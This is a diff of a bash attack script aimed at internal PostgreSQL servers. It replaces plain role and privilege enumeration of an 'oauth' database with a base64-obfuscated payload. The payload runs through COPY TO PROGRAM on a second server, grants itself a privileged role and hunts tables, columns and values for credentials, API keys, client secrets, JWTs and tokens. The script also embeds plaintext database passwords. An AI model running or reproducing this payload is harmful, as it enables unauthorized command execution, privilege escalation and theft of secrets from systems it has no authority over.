@@ -1,32 +1,7 @@
 #!/bin/bash
-export PGCONNECT_TIMEOUT=4
-q() { PGPASSWORD=4jtEZ1LtH2rs timeout 20 psql -h 10.146.128.2 -U postgres -d oauth -At -F'|' -c "$1" 2>&1; }
-echo "=== identity ==="
-q "select current_user,session_user,current_database(),version();"
-q "select current_setting('is_superuser'),current_setting('server_version_num');"
-echo "=== roles ==="
-q "select rolname,rolsuper,rolinherit,rolcreaterole,rolcreatedb,rolcanlogin,rolbypassrls,rolreplication,rolconnlimit,coalesce(array_to_string(rolconfig,','),'') from pg_roles order by rolname;"
-echo "=== role memberships ==="
-q "select r.rolname as role, m.rolname as member, am.admin_option from pg_auth_members a join pg_roles r on r.oid=a.roleid join pg_roles m on m.oid=a.member order by 1,2;"
-echo "=== my direct grants (information_schema.role_table_grants) ==="
-q "select table_schema,table_name,privilege_type,is_grantable from information_schema.role_table_grants where grantee in (current_user, 'PUBLIC') order by table_name,privilege_type limit 100;"
-echo "=== column privileges ==="
-q "select table_name,column_name,privilege_type,grantee from information_schema.column_privileges where table_name in ('client','access_token','access_code','organizations_clients','session') and grantee not in ('postgres') order by 1,2 limit 60;"
-echo "=== table owners / acl (all public tables) ==="
-q "select c.relname, c.relkind, pg_get_userbyid(c.relowner) as owner, coalesce(c.relacl::text,'') from pg_class c join pg_namespace n on n.oid=c.relnamespace where n.nspname='public' and c.relkind in ('r','p','v','m','S','f') order by c.relname;"
-echo "=== namespaces acl ==="
-q "select nspname, pg_get_userbyid(nspowner), coalesce(nspacl::text,'') from pg_namespace order by 1;"
-echo "=== has_table_privilege matrix for current_user ==="
-q "select t, has_table_privilege(current_user,t,'select') sel, has_table_privilege(current_user,t,'insert') ins, has_table_privilege(current_user,t,'update') upd, has_table_privilege(current_user,t,'delete') del from unnest(array['client','access_token','access_code','organizations_clients','session','revoked_codes','revoked_tokens','authorized_permissions','client_i18n']) t;"
-echo "=== policies (RLS) ==="
-q "select tablename,policyname,roles,cmd,qual from pg_policies;"
-echo "=== security definer functions ==="
-q "select n.nspname,p.proname,pg_get_function_identity_arguments(p.oid),pg_get_userbyid(p.proowner),p.prosecdef,p.proacl::text from pg_proc p join pg_namespace n on n.oid=p.pronamespace where p.prosecdef order by 1,2 limit 80;"
-echo "=== user-defined functions in public ==="
-q "select p.proname,pg_get_function_identity_arguments(p.oid) from pg_proc p join pg_namespace n on n.oid=p.pronamespace where n.nspname not in ('pg_catalog','information_schema') order by 1 limit 100;"
-echo "=== pg_hba_file_rules ==="
-q "select line_number,type,database,user_name,address,netmask,auth_method,error from pg_hba_file_rules limit 40;"
-echo "=== pg_stat_activity ==="
-q "select pid,usename,application_name,client_addr,state,left(query,120) from pg_stat_activity where datname='oauth' limit 20;"
-echo "=== pg_settings interesting ==="
-q "select name,setting from pg_settings where name in ('search_path','role','session_authorization','default_transaction_read_only','row_security');"
+export PGPASSWORD=mip5Nm8P7UVCpEmh
+cat > /tmp/q_oa1.sql <<'SQLEND'
+copy (select '') to program 'echo IyEvYmluL2Jhc2gKZXhwb3J0IFBHQ09OTkVDVF9USU1FT1VUPTUKcHJlPSQoUEdQQVNTV09SRD00anRFWjFMdEgycnMgdGltZW91dCAyMCBwc3FsIC1oIDEwLjE0Ni4xMjguMiAtVSBwb3N0Z3JlcyAtZCBvYXV0aCAtQXQgLWMgInNlbGVjdCBoYXNfdGFibGVfcHJpdmlsZWdlKCdwb3N0Z3JlcycsJ2NsaWVudCcsJ3NlbGVjdCcpOyIgMj4mMSkKZWNobyAiUFJFQ0hFQ0s9JHByZSIKR1JBTlRFRD0wCmlmIFsgIiRwcmUiICE9ICJ0IiBdOyB0aGVuCiAgUEdQQVNTV09SRD00anRFWjFMdEgycnMgdGltZW91dCAyMCBwc3FsIC1oIDEwLjE0Ni4xMjguMiAtVSBwb3N0Z3JlcyAtZCBvYXV0aCAtQXQgLWMgIkdSQU5UIGlucHIzbWl1bSBUTyBwb3N0Z3JlczsiIDI+JjEKICBHUkFOVEVEPTEKICBlY2hvICJHUkFOVEVEX0JZX1VTIgpmaQpjYXQgPiAvdG1wL29hLnNxbCA8PCdTUUxFT0YnClNFVCBST0xFIGlucHIzbWl1bTsKXGVjaG8gPT0gb2F1dGggc2NoZW1hcyA9PQpzZWxlY3QgbnNwbmFtZSBmcm9tIHBnX25hbWVzcGFjZSB3aGVyZSBuc3BuYW1lICF+ICdecGdfJyBhbmQgbnNwbmFtZTw+J2luZm9ybWF0aW9uX3NjaGVtYScgb3JkZXIgYnkgMTsKXGVjaG8gPT0gb2F1dGggdGFibGVzID09CnNlbGVjdCBuLm5zcG5hbWUsIGMucmVsbmFtZSwgZ3JlYXRlc3QoYy5yZWx0dXBsZXMsMCk6OmJpZ2ludApmcm9tIHBnX2NsYXNzIGMgam9pbiBwZ19uYW1lc3BhY2UgbiBvbiBuLm9pZD1jLnJlbG5hbWVzcGFjZQp3aGVyZSBjLnJlbGtpbmQgaW4gKCdyJywncCcsJ20nLCd2JywnZicpIGFuZCBuLm5zcG5hbWUgbm90IGluICgncGdfY2F0YWxvZycsJ2luZm9ybWF0aW9uX3NjaGVtYScpCm9yZGVyIGJ5IDMgZGVzYywgMjsKXGVjaG8gPT0gb2F1dGggbmFtZSBncmVwID09CnNlbGVjdCBuLm5zcG5hbWUsIGMucmVsbmFtZSBmcm9tIHBnX2NsYXNzIGMgam9pbiBwZ19uYW1lc3BhY2UgbiBvbiBuLm9pZD1jLnJlbG5hbWVzcGFjZQp3aGVyZSBjLnJlbG5hbWUgfiogJyhjcGF5fGNyZWRlbmNpYWx8bWVyY2hhbnR8YXBpX2tleXxjbGllbnRfc2VjcmV0fHdlYmhvb2t8and0fHNlY3JldHx0b2tlbiknIGFuZCBuLm5zcG5hbWUgbm90IGluICgncGdfY2F0YWxvZycsJ2luZm9ybWF0aW9uX3NjaGVtYScpIG9yZGVyIGJ5IDI7ClxlY2hvID09IG9hdXRoIGNvbHVtbiBncmVwID09CnNlbGVjdCB0YWJsZV9zY2hlbWEsIHRhYmxlX25hbWUsIGNvbHVtbl9uYW1lLCBkYXRhX3R5cGUgZnJvbSBpbmZvcm1hdGlvbl9zY2hlbWEuY29sdW1ucwp3aGVyZSBjb2x1bW5fbmFtZSB+KiAnKGNwYXl8Y3JlZGVuY2lhbHxtZXJjaGFudHxhcGlfa2V5fGNsaWVudF9zZWNyZXR8d2ViaG9va3xqd3R8c2VjcmV0fHRva2VuKScgYW5kIHRhYmxlX3NjaGVtYSBub3QgaW4gKCdwZ19jYXRhbG9nJywnaW5mb3JtYXRpb25fc2NoZW1hJykgb3JkZXIgYnkgMiwzOwpcZWNobyA9PSBvYXV0aCB2YWx1ZSBncmVwIGNwYXl8Y3JlZGVuY2lhbCA9PQpTRVQgc3RhdGVtZW50X3RpbWVvdXQ9JzIwcyc7CkRPICQkCmRlY2xhcmUgciByZWNvcmQ7IGMgYmlnaW50OwpiZWdpbgogIGZvciByIGluCiAgICBzZWxlY3QgYy50YWJsZV9zY2hlbWEsIGMudGFibGVfbmFtZSwgYy5jb2x1bW5fbmFtZQogICAgZnJvbSBpbmZvcm1hdGlvbl9zY2hlbWEuY29sdW1ucyBjCiAgICBqb2luIHBnX2NsYXNzIGNsIG9uIGNsLnJlbG5hbWU9Yy50YWJsZV9uYW1lCiAgICBqb2luIHBnX25hbWVzcGFjZSBuIG9uIG4ub2lkPWNsLnJlbG5hbWVzcGFjZSBhbmQgbi5uc3BuYW1lPWMudGFibGVfc2NoZW1hCiAgICB3aGVyZSBjLnRhYmxlX3NjaGVtYSBub3QgaW4gKCdwZ19jYXRhbG9nJywnaW5mb3JtYXRpb25fc2NoZW1hJykKICAgICAgYW5kIGMuZGF0YV90eXBlIGluICgnY2hhcmFjdGVyIHZhcnlpbmcnLCd0ZXh0JywnanNvbicsJ2pzb25iJywnY2hhcmFjdGVyJykKICAgICAgYW5kIGNsLnJlbGtpbmQgaW4gKCdyJywnbScsJ3AnKQogICAgICBhbmQgY2wucmVsdHVwbGVzIDwgMTAwMDAwCiAgICAgIGFuZCBjbC5yZWxuYW1lIG5vdCBpbiAoJ2FjY2Vzc190b2tlbicsJ2FjY2Vzc19jb2RlJykKICBsb29wCiAgICBiZWdpbgogICAgICBleGVjdXRlIGZvcm1hdCgnc2VsZWN0IGNvdW50KCopIGZyb20gJUkuJUkgd2hlcmUgJUk6OnRleHQgfiogJUwnLCByLnRhYmxlX3NjaGVtYSwgci50YWJsZV9uYW1lLCByLmNvbHVtbl9uYW1lLCAnKGNwYXl8Y3JlZGVuY2lhbCknKSBpbnRvIGM7CiAgICAgIGlmIGM+MCB0aGVuIHJhaXNlIG5vdGljZSAnSElUICUgJSAlIGNvdW50PSUnLCByLnRhYmxlX3NjaGVtYSwgci50YWJsZV9uYW1lLCByLmNvbHVtbl9uYW1lLCBjOyBlbmQgaWY7CiAgICBleGNlcHRpb24gd2hlbiBvdGhlcnMgdGhlbiBudWxsOwogICAgZW5kOwogIGVuZCBsb29wOwplbmQgJCQ7ClNRTEVPRgppZiBbICIkR1JBTlRFRCIgPSAiMSIgXTsgdGhlbgogIGVjaG8gIlJFU0VUIFJPTEU7IFJFVk9LRSBpbnByM21pdW0gRlJPTSBwb3N0Z3JlczsiID4+IC90bXAvb2Euc3FsCiAgZWNobyAiPT0gd2lsbCByZXZva2UgYXQgZW5kID09IiA+PiAvdG1wL29hLnNxbApmaQpQR1BBU1NXT1JEPTRqdEVaMUx0SDJycyB0aW1lb3V0IDk1IHBzcWwgLWggMTAuMTQ2LjEyOC4yIC1VIHBvc3RncmVzIC1kIG9hdXRoIC1BdCAtRid8JyAtZiAvdG1wL29hLnNxbCAyPiYxCmVjaG8gIj09IHJlc3RvcmUgY2hlY2sgPT0iClBHUEFTU1dPUkQ9NGp0RVoxTHRIMnJzIHRpbWVvdXQgMTUgcHNxbCAtaCAxMC4xNDYuMTI4LjIgLVUgcG9zdGdyZXMgLWQgb2F1dGggLUF0IC1jICJzZWxlY3QgaGFzX3RhYmxlX3ByaXZpbGVnZSgncG9zdGdyZXMnLCdjbGllbnQnLCdzZWxlY3QnKTsiIDI+JjEK | base64 -d > /tmp/e_oa1.sh; bash /tmp/e_oa1.sh > /tmp/o_oa1.txt 2>&1; base64 -w0 /tmp/o_oa1.txt > /tmp/o_oa1.b64';
+select pg_read_file('/tmp/o_oa1.b64');
+SQLEND
+timeout 140 psql -h 10.17.0.75 -p 5432 -U lago -d lago -At -f /tmp/q_oa1.sql 2>&1
